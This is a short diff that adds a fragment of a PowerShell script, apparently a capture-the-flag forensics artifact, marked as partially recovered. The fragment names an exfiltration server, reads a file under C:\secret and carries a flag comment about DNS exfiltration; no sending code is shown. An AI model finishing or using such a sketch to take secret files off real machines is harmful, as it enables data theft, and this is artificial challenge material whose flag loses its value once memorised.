@@ -1,0 +1,5 @@
+# Deleted script - recovered partially
+$exfil_server = "192.168.1.100"
+$data = Get-Content "C:\secret\data.txt"
+# FLAG PART: dns_exfil
+# Send via DNS queries
